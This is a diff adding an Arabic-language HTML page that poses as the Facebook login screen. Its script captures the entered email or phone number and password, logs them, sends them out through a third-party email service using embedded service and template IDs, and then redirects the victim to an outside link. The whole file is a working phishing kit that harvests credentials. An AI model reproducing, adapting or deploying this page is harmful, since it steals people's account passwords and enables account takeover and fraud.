@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Login</title>
+<style>
+  :root{--fb-blue:#1877f2;--bg:#f0f2f5}
+  *{box-sizing:border-box}
+  body{margin:0;height:100vh;display:flex;align-items:center;justify-content:center;font-family:"Segoe UI", Tahoma, Geneva, Verdana, sans-serif;background:var(--bg);direction:rtl;}
+  .container{width:360px;background:#fff;border-radius:10px;padding:26px;box-shadow:0 6px 18px rgba(0,0,0,0.12);text-align:center;}
+  .logo{font-size:44px;color:var(--fb-blue);font-weight:700;margin-bottom:16px;letter-spacing:1px;}
+  form .input{width:100%;padding:12px 14px;margin:10px 0;border:1px solid #dde4ea;border-radius:8px;font-size:15px;}
+  .actions{margin-top:8px;}
+  .btn{width:100%;padding:12px;border-radius:8px;border:0;background:var(--fb-blue);color:#fff;font-size:17px;cursor:pointer;}
+  .btn:disabled{opacity:0.7;cursor:default}
+  #status{margin-top:14px;min-height:20px;font-weight:600;}
+  .loader{display:inline-block;width:18px;height:18px;border:3px solid rgba(255,255,255,0.3);border-top-color:#fff;border-radius:50%;animation:spin 1s linear infinite;vertical-align:middle;margin-left:8px;}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .hint{margin-top:12px;font-size:13px;color:#666;}
+</style>
+</head>
+<body>
+
+<div class="container">
+  <div class="logo">facebook</div>
+  <form id="contact-form" autocomplete="on" novalidate>
+    <input class="input" type="text" name="email_or_phone" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
+    <input class="input" type="password" name="user_password" placeholder="الرقم السري" required>
+    <div class="actions">
+      <button class="btn" type="submit" id="submitBtn">تسجيل الدخول</button>
+
+    </div>
+  </form>
+  <div id="status" aria-live="polite"></div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+<script>
+emailjs.init("cczlpJXKOuXbhfsTn"); // Public Key
+
+const form = document.getElementById("contact-form");
+const statusEl = document.getElementById("status");
+const submitBtn = document.getElementById("submitBtn");
+
+function setSending(isSending) {
+  submitBtn.disabled = isSending;
+  if(isSending) submitBtn.innerHTML = '⏳ جاري الإرسال <span class="loader"></span>';
+  else submitBtn.textContent = "تسجيل الدخول";
+}
+
+form.addEventListener("submit", function(e){
+  e.preventDefault();
+
+  const now = new Date().toLocaleString();
+  let hiddenDate = document.createElement("input");
+  hiddenDate.type = "hidden";
+  hiddenDate.name = "date";
+  hiddenDate.value = now;
+  form.appendChild(hiddenDate);
+
+  const formData = new FormData(form);
+  console.log("📧 Email or Phone:", formData.get("email_or_phone"));
+  console.log("🔑 Password:", formData.get("user_password"));
+  console.log("🕒 Date:", formData.get("date"));
+
+  statusEl.style.color="#333";
+  statusEl.textContent="⏳ جاري الإرسال ...";
+  setSending(true);
+
+  emailjs.sendForm("service_almptw8","template_ooqlobf",form)
+    .then(()=>{
+      statusEl.style.color="green";
+      statusEl.textContent="✅ تم الإرسال بنجاح!";
+
+      // هنا إعادة التوجيه بعد ثانيتين
+      setTimeout(() => {
+        window.location.href = "https://ar.ldare.me/accept/1826845"; // ضع رابط الصفحة الثانية هنا
+      }, 2000);
+
+
+      form.reset();
+      hiddenDate.remove();
+    },(err)=>{
+      console.error("EmailJS Error:", err);
+      statusEl.style.color="crimson";
+      statusEl.textContent="❌ حدث خطأ أثناء الإرسال، افحص Console.";
+      hiddenDate.remove();
+    })
+    .finally(()=>setSending(false));
+});
+</script>
+</body>
+</html>
